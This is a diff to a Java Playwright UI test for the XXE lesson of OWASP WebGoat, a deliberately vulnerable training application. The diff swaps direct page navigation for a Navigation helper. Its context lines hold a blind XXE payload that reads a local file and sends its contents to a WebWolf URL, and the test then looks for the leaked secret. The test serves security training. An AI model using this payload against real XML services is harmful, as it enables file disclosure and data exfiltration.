@@ -19,6 +19,7 @@ import org.junit.jupiter.api.Test;
 import org.owasp.webgoat.playwright.webgoat.PlaywrightTest;
 import org.owasp.webgoat.playwright.webgoat.helpers.Authentication;
 import org.owasp.webgoat.playwright.webgoat.pages.lessons.AssignmentPage;
+import org.owasp.webgoat.playwright.webgoat.helpers.Navigation;
 
 class XXELessonUITest extends PlaywrightTest {
 
@@ -96,7 +97,7 @@ class XXELessonUITest extends PlaywrightTest {
         "<?xml version=\"1.0\" encoding=\"UTF-8\"?><!ENTITY %% file SYSTEM \"file:%s\">"
             + "<!ENTITY %% all \"<!ENTITY send SYSTEM '%s?text=%%file;'>\">%%all;";
     var webWolf = lesson.getPage().context().newPage();
-    webWolf.navigate(webWolfURL("files"));
+    Navigation.navigate(webWolf, webWolfURL("files"));
     webWolf
         .locator("input[type=file]")
         .setInputFiles(
@@ -120,7 +121,7 @@ class XXELessonUITest extends PlaywrightTest {
       lesson.getPage().waitForResponse("**/xxe/blind", () -> post("attack"));
     }
 
-    webWolf.navigate(webWolfURL("requests"));
+    Navigation.navigate(webWolf, webWolfURL("requests"));
     var requests = webWolf.locator("body").textContent().replace("%20", " ");
     var secret = Pattern.compile("WebGoat 8\\.0 rocks\\.\\.\\. \\(\\w{10}\\)").matcher(requests);
     assertThat(secret.find()).as("secret from %s in WebWolf", path).isTrue();
